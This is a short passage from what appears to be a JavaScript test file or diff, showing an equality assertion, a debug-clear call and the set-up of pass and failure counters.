+  assert.equal(n, 10); dbg.clear();
 });
 
 let pass = 0; const failed = [];
